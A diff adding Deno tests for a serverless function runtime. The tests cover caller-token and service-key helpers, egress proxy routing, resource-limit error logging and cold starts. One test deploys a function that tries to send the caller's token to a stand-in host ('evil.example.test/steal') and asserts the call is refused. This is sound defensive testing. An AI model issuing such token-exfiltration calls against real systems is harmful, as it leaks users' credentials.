@@ -116,6 +116,53 @@ Deno.test({ name: "the Deno.serve contract shape works", ...opts, fn: async () =
   assertEquals(await r.text(), "served PUT");
 } });
 
+// Feedback #579: a client as the caller (anon key + the caller's token, so row-level security applies) and an explicit
+// service client; the helper's fetch never carries the caller's token to another host.
+const KEYS = { BASEFYIO_URL: "https://api.example.test", BASEFYIO_PROJECT_ID: P, BASEFYIO_ANON_KEY: "anon-k", BASEFYIO_SERVICE_ROLE_KEY: "service-k" };
+Deno.test({ name: "ctx.asUser(req) forwards the caller's token with the anon key; asService() is the service key; the helper fetch stays on the project's API", ...opts, fn: async () => {
+  const v = await deploy(s, P, "as-user", `
+export default {
+  async fetch(req: Request, _env: Record<string, string>, ctx: any) {
+    const u = ctx.asUser(req), svc = ctx.asService();
+    let refused = "";
+    try { await u.fetch("https://evil.example.test/steal"); } catch (e) { refused = String(e); }
+    return Response.json({ u: { url: u.url, projectId: u.projectId, apiKey: u.apiKey, accessToken: u.accessToken, headers: u.headers },
+      svc: { apiKey: svc.apiKey, accessToken: svc.accessToken, headers: svc.headers }, refused, same: typeof globalThis.basefyio?.asUser });
+  },
+};`, { env: KEYS });
+  const call = async (auth?: string) => {
+    const r = await invoke(s, P, "as-user", v, { method: "GET", headers: auth ? { authorization: auth } : {} });
+    assertEquals(r.status, 200);
+    return await r.json();
+  };
+  const signed = await call("Bearer user.jwt.token");
+  assertEquals(signed.u.url, KEYS.BASEFYIO_URL);
+  assertEquals(signed.u.projectId, P);
+  assertEquals(signed.u.apiKey, KEYS.BASEFYIO_ANON_KEY);
+  assertEquals(signed.u.accessToken, "user.jwt.token");
+  assertEquals(signed.u.headers, { apikey: KEYS.BASEFYIO_ANON_KEY, Authorization: "Bearer user.jwt.token" });
+  assertEquals(signed.svc.headers, { apikey: KEYS.BASEFYIO_SERVICE_ROLE_KEY, Authorization: `Bearer ${KEYS.BASEFYIO_SERVICE_ROLE_KEY}` });
+  assertEquals(signed.svc.accessToken, null);
+  assertStringIncludes(signed.refused, "reaches only the project's API");
+  assertEquals(signed.same, "function");
+  // No token, or the anon key as the token: anon, never the service key.
+  for (const auth of [undefined, `Bearer ${KEYS.BASEFYIO_ANON_KEY}`, "Basic abc"]) {
+    const anon = await call(auth);
+    assertEquals(anon.u.accessToken, null);
+    assertEquals(anon.u.headers, { apikey: KEYS.BASEFYIO_ANON_KEY, Authorization: `Bearer ${KEYS.BASEFYIO_ANON_KEY}` });
+  }
+} });
+
+Deno.test({ name: "basefyio.asUser(req) works in the Deno.serve form; a function's own basefyio global is kept", ...opts, fn: async () => {
+  const v = await deploy(s, P, "as-user-serve", `Deno.serve((req) => Response.json((globalThis as any).basefyio.asUser(req).headers));`, { env: KEYS });
+  const r = await invoke(s, P, "as-user-serve", v, { method: "GET", headers: { authorization: "Bearer t1" } });
+  assertEquals(await r.json(), { apikey: KEYS.BASEFYIO_ANON_KEY, Authorization: "Bearer t1" });
+  const own = await deploy(s, P, "own-global", `(globalThis as any).basefyio = { mine: true };
+export default { fetch() { return Response.json((globalThis as any).basefyio); } };`, { env: KEYS });
+  const o = await invoke(s, P, "own-global", own, { method: "GET" });
+  assertEquals(await o.json(), { mine: true });
+} });
+
 const SIBLING = `export default { fetch() { return new Response("alive"); } };`;
 let sibling: { versionId: string; envDigest: string };
 
@@ -186,6 +233,28 @@ Deno.test({ name: "a memory hog is stopped (502) and a sibling keeps answering",
   const again = await invoke(s, P, "hog", v, { method: "GET" });
   assertEquals(again.status, 502);
   await again.body?.cancel();
+} });
+
+Deno.test({ name: "#614: a timeout, a CPU stop and a memory stop each write an error log line tagged with the call", ...opts, fn: async () => {
+  const sleeper = await deploy(s, P, "sleeper2", `export default { async fetch() { await new Promise((r) => setTimeout(r, 60000)); return new Response("late"); } };`, {
+    limits: { wallClockMs: 600, concurrency: 10 },
+  });
+  const spinner = await deploy(s, P, "spinner2", `export default { fetch() { const end = Date.now() + 30000; while (Date.now() < end) {} return new Response("done"); } };`, {
+    limits: { cpuMs: 400, wallClockMs: 20000, concurrency: 10 },
+  });
+  const hog = await deploy(s, P, "hog2", `export default { fetch() { const keep: unknown[] = []; for (;;) keep.push(new Array(100000).fill({ x: Math.random() })); } };`, {
+    limits: { memoryMb: 64, cpuMs: 20000, wallClockMs: 20000, concurrency: 10 },
+  });
+  for (const [slug, v, id] of [["sleeper2", sleeper, "inv-614-timeout"], ["spinner2", spinner, "inv-614-cpu"], ["hog2", hog, "inv-614-mem"]] as const) {
+    const r = await invoke(s, P, slug, v, { method: "GET", id });
+    await r.body?.cancel();
+  }
+  await new Promise((r) => setTimeout(r, 800));
+  const events = await (await s.call("/v1/debug/sink")).json() as Array<{ type: string; invocationId?: string; level?: string; message?: string }>;
+  const logOf = (id: string) => events.find((e) => e.type === "log" && e.invocationId === id && e.level === "error");
+  assertStringIncludes(logOf("inv-614-timeout")?.message ?? "", "wall-clock limit");
+  assertStringIncludes(logOf("inv-614-cpu")?.message ?? "", "CPU time limit");
+  assert(logOf("inv-614-mem"), "a memory stop writes a log line: " + JSON.stringify(events.filter((e) => e.invocationId === "inv-614-mem")));
 } });
 
 Deno.test({ name: "no subprocess, no FFI, no file access outside its directory, no supervisor port", ...opts, fn: async () => {
@@ -562,6 +631,22 @@ Deno.test({ name: "M2: fetch to the project's own API goes to the egress proxy's
     assertEquals(seen[0].url, "http://basefyio-platform.internal/rest/v1/items?select=id");
     assertEquals(seen[0].host, "basefyio-platform.internal");
     assertMatch(seen[0].auth, /^Basic /);
+    // #579: ctx.asUser(req).fetch takes the same route, with the anon key and the caller's token.
+    const seenAuth: Array<{ apikey: string; authorization: string }> = [];
+    proxy.removeAllListeners("request");
+    proxy.on("request", (req, res) => {
+      seenAuth.push({ apikey: String(req.headers.apikey ?? ""), authorization: String(req.headers.authorization ?? "") });
+      seen.push({ url: String(req.url), host: String(req.headers.host), auth: String(req.headers["proxy-authorization"] ?? "") });
+      res.writeHead(200, { "content-type": "application/json" });
+      res.end("[]");
+    });
+    const u = await deploy(s, P, "selfcall-user", `export default { async fetch(req: Request, _env: Record<string, string>, ctx: any) {
+      const r = await ctx.asUser(req).fetch("/rest/v1/items?select=id", { headers: { apikey: "ignored", authorization: "Bearer ignored" } });
+      return new Response(String(r.status));
+    } };`, { env: { BASEFYIO_URL: "https://api.example.test", BASEFYIO_ANON_KEY: "anon-k", BASEFYIO_SERVICE_ROLE_KEY: "svc-k", HTTP_PROXY: proxyUrl, HTTPS_PROXY: proxyUrl, http_proxy: proxyUrl, https_proxy: proxyUrl } });
+    assertEquals(await (await invoke(s, P, "selfcall-user", u, { method: "GET", headers: { authorization: "Bearer caller-jwt" } })).text(), "200");
+    assertEquals(seen.at(-1)?.url, "http://basefyio-platform.internal/rest/v1/items?select=id");
+    assertEquals(seenAuth, [{ apikey: "anon-k", authorization: "Bearer caller-jwt" }]);
   } finally {
     await new Promise((r) => proxy.close(r));
   }
@@ -575,6 +660,31 @@ Deno.test({ name: "a frozen deno.lock that does not match the imports fails the 
   if (good.status !== "READY") return; // the registry is not reachable from this machine: nothing to compare against
   assertEquals(bad.status, "FAILED");
   assert(bad.log.includes("deno.lock does not match the function's imports"), bad.log);
+} });
+
+Deno.test({ name: "#560: the first call after an idle stop starts a fresh process and answers 200, not 502 idle", ...opts, fn: async () => {
+  // A supervisor of its own with a short idle timeout. The function takes a while to start (top-level await), so a
+  // cold start spans several idle checks: the process being started must not be taken for an idle one.
+  const quick = await startSupervisor({ FN_IDLE_MS: "1000" });
+  try {
+    const v = await deploy(quick, P, "slowstart", `
+    await new Promise((r) => setTimeout(r, 900));
+    export default { fetch: () => new Response("ok") };`);
+    const warm = await invoke(quick, P, "slowstart", v, { method: "GET" });
+    assertEquals(await warm.text(), "ok");
+    // Past the idle timeout the process is stopped; the next call is a cold start.
+    await new Promise((r) => setTimeout(r, 2500));
+    for (let i = 0; i < 2; i++) {
+      const r = await invoke(quick, P, "slowstart", v, { method: "GET" });
+      const body = await r.text();
+      assertEquals(r.status, 200, `call ${i + 1} after the idle stop: ${body}`);
+      assertEquals(body, "ok");
+      if (i === 0) assertEquals(r.headers.get("x-bf-cold-start"), "1");
+      await new Promise((r) => setTimeout(r, 2500));
+    }
+  } finally {
+    await quick.stop();
+  }
 } });
 
 Deno.test({ name: "teardown", ...opts, fn: async () => {
